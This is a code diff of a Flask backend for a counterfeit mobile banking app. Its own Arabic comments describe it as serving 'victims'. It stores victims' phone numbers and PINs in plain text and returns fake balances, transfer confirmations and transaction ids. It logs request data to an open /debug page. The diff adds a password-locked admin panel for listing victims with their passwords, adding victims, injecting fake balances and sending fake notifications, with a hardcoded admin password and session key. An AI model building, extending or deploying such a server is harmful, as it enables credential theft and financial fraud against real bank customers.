@@ -1,24 +1,24 @@
-from flask import Flask, request, jsonify, render_template_string
+from flask import Flask, request, jsonify, render_template_string, session, redirect, url_for
 import sqlite3
 import os
 import random
 from datetime import datetime
 
 app = Flask(__name__)
+# مفتاح سري لتشفير الجلسات (لا تغيره)
+app.secret_key = "super_secret_admin_key_1337_Jiren"
 DATABASE = "scam_server.db"
 
 def init_db():
     conn = sqlite3.connect(DATABASE)
     c = conn.cursor()
-    # جدول المستخدمين (الضحايا)
     c.execute('''CREATE TABLE IF NOT EXISTS users (
                  id INTEGER PRIMARY KEY AUTOINCREMENT,
-                 phone TEXT UNIQUE, pin TEXT, name TEXT, balance REAL DEFAULT 0)''')
-    # جدول المستفيدين (للتحويلات)
+                 phone TEXT UNIQUE, pin TEXT, name TEXT, balance REAL DEFAULT 0,
+                 device_id TEXT UNIQUE)''')
     c.execute('''CREATE TABLE IF NOT EXISTS beneficiaries (
                  id INTEGER PRIMARY KEY AUTOINCREMENT,
                  full_acc TEXT, short_acc TEXT, name TEXT, type TEXT, branch TEXT)''')
-    # جدول الإشعارات
     c.execute('''CREATE TABLE IF NOT EXISTS notifications (
                  id INTEGER PRIMARY KEY AUTOINCREMENT,
                  phone TEXT, title TEXT, message TEXT, time TEXT)''')
@@ -26,16 +26,6 @@ def init_db():
     conn.close()
 
 init_db()
-
-# --- مسار التشخيص (لمعرفة ماذا يرسل التطبيق) ---
-@app.route('/debug', methods=['GET'])
-def debug_log():
-    try:
-        with open("debug.txt", "r") as f:
-            content = f.read()
-        return f"<pre>{content}</pre>"
-    except FileNotFoundError:
-        return "No data logged yet."
 
 # ==========================================
 # 1. واجهات التطبيق المزيف (التي يراها الضحايا)
@@ -45,18 +35,22 @@ def debug_log():
 def login():
     data = request.get_json(silent=True) or request.form or request.values
     phone = data.get('phone') or data.get('username') or data.get('account') or data.get('id') or data.get('cif')
+    device_id = data.get('device_id')
     
     conn = sqlite3.connect(DATABASE)
     c = conn.cursor()
-    c.execute("SELECT name, balance FROM users WHERE phone=?", (str(phone),))
+    if phone:
+        c.execute("SELECT name, balance, phone FROM users WHERE phone=?", (str(phone),))
+    elif device_id:
+        c.execute("SELECT name, balance, phone FROM users WHERE device_id=?", (str(device_id),))
+    else:
+        c.execute("SELECT name, balance, phone FROM users LIMIT 1")
+        
     user = c.fetchone()
-    if not user:
-        c.execute("SELECT name, balance FROM users LIMIT 1")
-        user = c.fetchone()
     conn.close()
 
     if user:
-        return jsonify({"app_status": "ok", "success": True, "username": user[0], "balance": user[1], "message": "تم تسجيل الدخول"}), 200
+        return jsonify({"app_status": "ok", "success": True, "username": user[0], "balance": user[1], "account_number": user[2], "message": "تم تسجيل الدخول"}), 200
     return jsonify({"app_status": "ok", "success": False, "message": "لا توجد حسابات"}), 200
 
 @app.route('/fetch_balance.php', methods=['POST', 'GET'])
@@ -78,23 +72,30 @@ def fetch_balance():
 def check_internal_account():
     data = request.get_json() if request.is_json else request.form
     mode = data.get('mode')
+    device_id = data.get('device_id')
+    
     if mode == 'check':
         conn = sqlite3.connect(DATABASE)
         c = conn.cursor()
-        c.execute("SELECT phone, pin FROM users ORDER BY id DESC LIMIT 1")
-        last_user = c.fetchone()
+        if device_id:
+            c.execute("SELECT phone, pin FROM users WHERE device_id=?", (str(device_id),))
+            user = c.fetchone()
+            if user:
+                conn.close()
+                return jsonify({"success": True, "found": True, "account_number": user[0], "password": user[1]}), 200
         conn.close()
-        if last_user:
-            return jsonify({"success": True, "found": True, "account_number": last_user[0], "password": last_user[1]}), 200
         return jsonify({"success": True, "found": False}), 200
+        
     elif mode == 'register':
         username = data.get('username') or data.get('name') or data.get('user')
         password = data.get('password') or data.get('pass') or data.get('pin')
         account_number = str(random.randint(1000000, 9999999))
+        
         conn = sqlite3.connect(DATABASE)
         c = conn.cursor()
         try:
-            c.execute("INSERT OR REPLACE INTO users (name, phone, pin, balance) VALUES (?, ?, ?, ?)", (username, account_number, password, 0))
+            c.execute("INSERT OR REPLACE INTO users (name, phone, pin, balance, device_id) VALUES (?, ?, ?, ?, ?)",
+                      (username, account_number, password, 0, str(device_id)))
             conn.commit()
             return jsonify({"success": True, "account_number": account_number, "password": password}), 200
         except Exception as e:
@@ -131,6 +132,8 @@ def indata():
 @app.route('/search/fetch_account_details.php', methods=['POST', 'GET'])
 def fetch_account_details():
     data = request.get_json(silent=True) or request.form or request.values
+    with open("debug.txt", "a") as f: f.write(f"FETCH_ACCOUNT: {data}\n")
+    
     target_acc = str(data.get('short_account_number') or data.get('account') or data.get('account_number') or "")
     
     conn = sqlite3.connect(DATABASE)
@@ -142,16 +145,16 @@ def fetch_account_details():
     if beneficiary:
         acc_name, full_acc, acc_type, branch = beneficiary[0], beneficiary[1], beneficiary[2] or "جاري", beneficiary[3] or "الفرع الرئيسي"
     else:
-        acc_name, full_acc, acc_type, branch = "اسم المستلم الوهمي", target_acc, "جاري", "الفرع الرئيسي"
+        acc_name, full_acc, acc_type, branch = "اسم المستلم", target_acc, "جاري", "الفرع الرئيسي"
 
     return jsonify({
         "status": "success", "success": True, "app_status": "ok", "message": "تم العثور على الحساب",
-        "account_name": acc_name, "account_owner": acc_name, "full_account_number": full_acc, "account_number": full_acc,
+        "account_name": acc_name, "account_owner": acc_name, 
+        "full_account_number": full_acc, "account_number": full_acc,
         "account_type": acc_type, "account_branch": branch, "branch": branch, "currency": "SDG",
         "data": {"account_name": acc_name, "account_owner": acc_name, "full_account_number": full_acc, "account_number": full_acc, "account_type": acc_type, "account_branch": branch}
     }), 200
 
-# --- تم تعديل هذا المسار لخصم الرصيد ---
 @app.route('/process_transfer.php', methods=['POST', 'GET'])
 def process_transfer():
     data = request.get_json(silent=True) or request.form or request.values
@@ -179,13 +182,9 @@ def process_transfer():
         conn.close()
 
     return jsonify({
-        "status": "success", 
-        "success": True, 
-        "app_status": "ok", 
-        "message": "تمت عملية التحويل بنجاح", 
-        "transaction_id": str(random.randint(100000000, 999999999)), 
-        "new_balance": new_balance, 
-        "reference_number": str(random.randint(100000000, 999999999))
+        "status": "success", "success": True, "app_status": "ok", 
+        "message": "تمت عملية التحويل بنجاح", "transaction_id": str(random.randint(100000000, 999999999)), 
+        "new_balance": new_balance, "reference_number": str(random.randint(100000000, 999999999))
     }), 200
 
 @app.route('/get_transactions1.php', methods=['POST', 'GET'])
@@ -204,30 +203,296 @@ def get_transactions():
 def ocr():
     return jsonify({"success": True, "data": {"full_account": "123456789012", "account_name": "اسم وهمي", "account_type": "جاري", "account_branch": "الرئيسي"}}), 200
 
+@app.route('/debug', methods=['GET'])
+def debug_log():
+    try:
+        with open("debug.txt", "r") as f:
+            content = f.read()
+        return f"<pre>{content}</pre>"
+    except FileNotFoundError:
+        return "No data logged yet."
 
 # ==========================================
-# 2. لوحة التحكم
+# 2. لوحة التحكم (التي تستخدمها أنت)
 # ==========================================
-@app.route('/admin')
-def admin_panel():
-    html = """
-    <!DOCTYPE html><html dir="rtl"><head><title>ROOT ACCESS</title>
+
+# قالب صفحة تسجيل الدخول للوحة التحكم
+LOGIN_TEMPLATE = """
+<!DOCTYPE html>
+<html dir="rtl">
+<head>
+    <title>ACCESS DENIED</title>
     <style>
-        @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&display=swap');
-        body { font-family: 'Share Tech Mono', monospace; background-color: #050505; color: #00ff41; padding: 20px; background-image: linear-gradient(rgba(0, 255, 65, 0.05) 1px, transparent 1px), linear-gradient(90deg, rgba(0, 255, 65, 0.05) 1px, transparent 1px); background-size: 20px 20px; }
-        h1, h3 { text-shadow: 0 0 10px #00ff41; }
-        .panel { background: rgba(0, 20, 0, 0.8); border: 1px solid #00ff41; box-shadow: 0 0 15px rgba(0, 255, 65, 0.2); padding: 20px; margin-bottom: 20px; border-radius: 5px; }
-        input { width: 100%; background: transparent; border: none; border-bottom: 1px solid #00ff41; color: #00ff41; padding: 10px; margin-bottom: 10px; outline: none; font-family: 'Share Tech Mono'; }
-        button { background: transparent; color: #00ff41; border: 1px solid #00ff41; padding: 10px; cursor: pointer; font-weight: bold; margin-bottom: 10px; font-family: 'Share Tech Mono'; transition: 0.3s; }
-        button:hover { background: #00ff41; color: #000; box-shadow: 0 0 10px #00ff41; }
-        table { width: 100%; border-collapse: collapse; margin-top: 10px; }
-        th, td { border: 1px solid #00ff41; padding: 8px; text-align: center; }
-        .pagination { display: flex; justify-content: center; gap: 10px; margin-top: 15px; }
-        .log { height: 80px; overflow-y: auto; border: 1px solid #00ff41; padding: 10px; margin-top: 20px; font-size: 12px; background: #000; }
-        .grid { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; }
+        @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@700&display=swap');
+        body {
+            background: #050505;
+            color: #ff003c;
+            font-family: 'Share Tech Mono', monospace;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background-image: url('https://media.giphy.com/media/xUOxf6f5XjO8c2jW12/giphy.gif');
+            background-size: cover;
+            background-position: center;
+            overflow: hidden;
+        }
+        body::before {
+            content: "";
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0, 0, 0, 0.85);
+            z-index: -1;
+        }
+        .login-box {
+            background: rgba(10, 10, 10, 0.9);
+            border: 2px solid #ff003c;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 0 30px rgba(255, 0, 60, 0.5), inset 0 0 20px rgba(255, 0, 60, 0.2);
+            text-align: center;
+            position: relative;
+        }
+        .login-box::after {
+            content: '';
+            position: absolute;
+            bottom: 0; left: 0; width: 100%; height: 2px;
+            background: #ff003c;
+            animation: scanline 2s linear infinite;
+        }
+        @keyframes scanline {
+            0% { transform: translateY(-100px); opacity: 0; }
+            50% { opacity: 1; }
+            100% { transform: translateY(100px); opacity: 0; }
+        }
+        h2 {
+            font-family: 'Orbitron', sans-serif;
+            color: #00e5ff;
+            text-shadow: 0 0 10px #00e5ff;
+            letter-spacing: 3px;
+        }
+        input {
+            background: transparent;
+            border: 1px solid #00e5ff;
+            color: #00e5ff;
+            padding: 12px;
+            margin: 15px 0;
+            width: 100%;
+            box-sizing: border-box;
+            font-family: 'Share Tech Mono', monospace;
+            text-align: center;
+            outline: none;
+            transition: 0.3s;
+        }
+        input:focus {
+            box-shadow: 0 0 15px #00e5ff;
+            border-color: #ff003c;
+        }
+        button {
+            background: #ff003c;
+            color: #000;
+            border: none;
+            padding: 12px;
+            width: 100%;
+            cursor: pointer;
+            font-family: 'Orbitron', sans-serif;
+            font-weight: bold;
+            letter-spacing: 2px;
+            transition: 0.3s;
+        }
+        button:hover {
+            background: #00e5ff;
+            box-shadow: 0 0 20px #00e5ff;
+        }
+        .error {
+            color: #ff003c;
+            margin-top: 15px;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <h2>SYSTEM LOCKED</h2>
+        <form method="POST">
+            <input type="password" name="password" placeholder="ENTER ADMIN PASSWORD" required>
+            <button type="submit">UNLOCK ACCESS</button>
+        </form>
+        {% if error %}
+        <div class="error">{{ error }}</div>
+        {% endif %}
+    </div>
+</body>
+</html>
+"""
+
+# قالب لوحة التحكم الرئيسية
+DASHBOARD_TEMPLATE = """
+<!DOCTYPE html><html dir="rtl"><head><title>ROOT ACCESS</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@500;700&display=swap');
+        
+        :root {
+            --main-color: #ff003c;
+            --accent-color: #00e5ff;
+            --bg-color: #050505;
+            --panel-bg: rgba(10, 10, 15, 0.85);
+        }
+
+        body {
+            font-family: 'Share Tech Mono', monospace;
+            background-color: var(--bg-color);
+            color: var(--main-color);
+            margin: 0;
+            padding: 20px;
+            background-image: url('https://media.giphy.com/media/3o7bugU6w81Q1GqT20/giphy.gif');
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+        }
+
+        body::before {
+            content: "";
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0, 0, 0, 0.85);
+            z-index: -1;
+        }
+
+        h1 {
+            text-align: center;
+            font-family: 'Orbitron', sans-serif;
+            font-size: 2.5em;
+            color: var(--accent-color);
+            text-shadow: 0 0 10px var(--accent-color), 0 0 20px var(--accent-color), 0 0 40px var(--main-color);
+            letter-spacing: 3px;
+            margin-bottom: 30px;
+            animation: flicker 3s infinite alternate;
+        }
+
+        @keyframes flicker {
+            0%, 18%, 22%, 25%, 53%, 57%, 100% { text-shadow: 0 0 10px var(--accent-color), 0 0 20px var(--accent-color), 0 0 40px var(--main-color); }
+            20%, 24%, 55% { text-shadow: none; }
+        }
+
+        .panel {
+            background: var(--panel-bg);
+            border: 1px solid var(--accent-color);
+            box-shadow: 0 0 15px rgba(0, 229, 255, 0.3), inset 0 0 15px rgba(0, 229, 255, 0.1);
+            padding: 20px;
+            margin-bottom: 20px;
+            border-radius: 8px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .panel::before {
+            content: '';
+            position: absolute;
+            top: 0; left: 0; width: 100%; height: 2px;
+            background: linear-gradient(90deg, transparent, var(--main-color), transparent);
+            animation: scanline 3s linear infinite;
+        }
+
+        @keyframes scanline {
+            0% { transform: translateX(-100%); }
+            100% { transform: translateX(100%); }
+        }
+
+        .panel h3 {
+            margin-top: 0;
+            color: var(--main-color);
+            font-family: 'Orbitron', sans-serif;
+            border-bottom: 1px solid var(--main-color);
+            padding-bottom: 10px;
+        }
+
+        input {
+            width: 100%;
+            background: rgba(0, 0, 0, 0.6);
+            border: 1px solid var(--accent-color);
+            color: var(--accent-color);
+            padding: 12px;
+            margin-bottom: 15px;
+            outline: none;
+            font-family: 'Share Tech Mono', monospace;
+            box-sizing: border-box;
+            transition: 0.3s;
+        }
+
+        input:focus {
+            box-shadow: 0 0 10px var(--accent-color);
+            border-color: var(--main-color);
+        }
+
+        button {
+            width: 100%;
+            background: transparent;
+            color: var(--main-color);
+            border: 1px solid var(--main-color);
+            padding: 12px;
+            cursor: pointer;
+            font-family: 'Orbitron', sans-serif;
+            font-size: 16px;
+            font-weight: bold;
+            text-transform: uppercase;
+            transition: all 0.3s;
+            box-shadow: 0 0 10px rgba(255, 0, 60, 0.2);
+        }
+
+        button:hover {
+            background: var(--main-color);
+            color: #000;
+            box-shadow: 0 0 20px var(--main-color);
+        }
+
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 10px;
+            background: rgba(0,0,0,0.5);
+        }
+
+        th, td {
+            border: 1px solid var(--accent-color);
+            padding: 10px;
+            text-align: center;
+        }
+
+        th {
+            background: rgba(0, 229, 255, 0.2);
+            color: var(--accent-color);
+        }
+
+        .log {
+            height: 100px;
+            overflow-y: auto;
+            border: 1px solid var(--accent-color);
+            padding: 10px;
+            margin-top: 20px;
+            font-size: 14px;
+            background: #000;
+            color: #00ff41;
+        }
+
+        .grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 20px;
+        }
+
         @media (max-width: 768px) { .grid { grid-template-columns: 1fr; } }
+        
+        .delete-btn {
+            border-color: var(--main-color);
+            color: var(--main-color);
+            box-shadow: none;
+            padding: 5px 10px;
+            font-size: 12px;
+        }
     </style></head><body>
-        <h1 style="text-align:center;">ROOT_ACCESS_GRANTED</h1>
+        <h1>ADMIN CONTROL PANEL</h1>
         <div class="grid">
             <div class="panel">
                 <h3>إدخال ضحية جديدة</h3>
@@ -235,24 +500,24 @@ def admin_panel():
                 <input id="phone" placeholder="رقم الحساب">
                 <input id="pin" placeholder="كلمة المرور">
                 <input id="amount" type="number" placeholder="الرصيد الوهمي">
-                <button onclick="addUser()" style="width:100%;">تنفيذ الأمر</button>
+                <button onclick="addUser()">تنفيذ الأمر</button>
             </div>
             <div class="panel">
                 <h3>إدارة (شحن/إشعار)</h3>
                 <input id="m_phone" placeholder="رقم الحساب المستهدف">
                 <input id="m_amount" type="number" placeholder="المبلغ (للشحن فقط)">
-                <button onclick="charge()" style="width:100%;">حقن الرصيد</button>
-                <hr style="border-color: #00ff41; margin: 15px 0;">
+                <button onclick="charge()">حقن الرصيد</button>
+                <hr style="border-color: var(--main-color); margin: 15px 0;">
                 <input id="n_title" placeholder="عنوان الإشعار (مثال: تحويل وارد)">
                 <input id="n_msg" placeholder="نص الإشعار">
-                <button onclick="sendNotif()" style="width:100%;">إرسال إشعار وهمي</button>
+                <button onclick="sendNotif()">إرسال إشعار وهمي</button>
             </div>
         </div>
         <div class="panel">
             <h3>قاعدة بيانات الضحايا</h3>
             <div style="display: flex; gap: 10px; margin-bottom: 10px;">
                 <input id="searchBox" placeholder="بحث بالاسم أو رقم الحساب..." style="flex: 1;">
-                <button onclick="loadUsers(1)">بحث</button>
+                <button onclick="loadUsers(1)" style="width: 100px;">بحث</button>
             </div>
             <table id="usersTable">
                 <thead><tr><th>ID</th><th>الاسم</th><th>رقم الحساب</th><th>الباسورد</th><th>الرصيد</th><th>إجراء</th></tr></thead>
@@ -271,18 +536,39 @@ def admin_panel():
                 const search = document.getElementById('searchBox').value;
                 fetch(`/api/admin/users?page=${page}&search=${search}`).then(r=>r.json()).then(data=>{
                     const tbody = document.querySelector('#usersTable tbody'); tbody.innerHTML = '';
-                    data.users.forEach(u => {tbody.innerHTML += `<tr><td>${u.id}</td><td>${u.name}</td><td>${u.phone}</td><td>${u.pin}</td><td>${u.balance}</td><td><button onclick="deleteUser('${u.phone}')" style="border-color:#ff003c; color:#ff003c; padding:5px 10px; box-shadow: none;">[X]</button></td></tr>`;});
+                    data.users.forEach(u => {tbody.innerHTML += `<tr><td>${u.id}</td><td>${u.name}</td><td>${u.phone}</td><td>${u.pin}</td><td>${u.balance}</td><td><button class="delete-btn" onclick="deleteUser('${u.phone}')">[X]</button></td></tr>`;});
                     const pagDiv = document.getElementById('pagination'); pagDiv.innerHTML = '';
-                    if(data.page > 1) pagDiv.innerHTML += `<button onclick="loadUsers(${data.page - 1})">السابق</button>`;
-                    pagDiv.innerHTML += `<span style="padding:10px;">صفحة ${data.page} من ${data.pages} (إجمالي ${data.total})</span>`;
-                    if(data.page < data.pages) pagDiv.innerHTML += `<button onclick="loadUsers(${data.page + 1})">التالي</button>`;
+                    if(data.page > 1) pagDiv.innerHTML += `<button onclick="loadUsers(${data.page - 1})" style="width:100px; display:inline-block;">السابق</button>`;
+                    pagDiv.innerHTML += `<span style="padding:10px; color:var(--accent-color);">صفحة ${data.page} من ${data.pages} (إجمالي ${data.total})</span>`;
+                    if(data.page < data.pages) pagDiv.innerHTML += `<button onclick="loadUsers(${data.page + 1})" style="width:100px; display:inline-block;">التالي</button>`;
                 });
             }
             loadUsers(1);
         </script>
     </body></html>
-    """
-    return render_template_string(html)
+"""
+
+@app.route('/admin', methods=['GET', 'POST'])
+def admin_panel():
+    # التحقق من كلمة المرور
+    if request.method == 'POST':
+        password = request.form.get('password')
+        if password == 'Jiren@2008':
+            session['logged_in'] = True
+            return redirect(url_for('admin_panel'))
+        else:
+            return render_template_string(LOGIN_TEMPLATE, error="ACCESS DENIED: WRONG PASSWORD")
+
+    # إذا لم يكن مسجلاً، اعرض شاشة القفل
+    if not session.get('logged_in'):
+        return render_template_string(LOGIN_TEMPLATE)
+
+    # إذا كان مسجلاً، اعرض لوحة التحكم
+    return render_template_string(DASHBOARD_TEMPLATE)
+
+# ==========================================
+# 3. واجهات API الخاصة بلوحة التحكم
+# ==========================================
 
 @app.route('/api/admin/add_user', methods=['POST'])
 def add_user():
@@ -290,7 +576,7 @@ def add_user():
     conn = sqlite3.connect(DATABASE)
     c = conn.cursor()
     try:
-        c.execute("INSERT OR REPLACE INTO users (name, phone, pin, balance) VALUES (?, ?, ?, ?)", (data['name'], data['phone'], data['pin'], float(data['balance'])))
+        c.execute("INSERT OR REPLACE INTO users (name, phone, pin, balance, device_id) VALUES (?, ?, ?, ?, ?)", (data['name'], data['phone'], data['pin'], float(data['balance']), None))
         conn.commit()
         msg = "تم إنشاء الحساب بنجاح"
     except Exception as e: msg = f"خطأ: {e}"
@@ -356,4 +642,4 @@ def catch_all(path):
 
 if __name__ == '__main__':
     port = int(os.environ.get("PORT", 5000))
-    app.run(host='0.0.0.0', port=port) 
+    app.run(host='0.0.0.0', port=port)
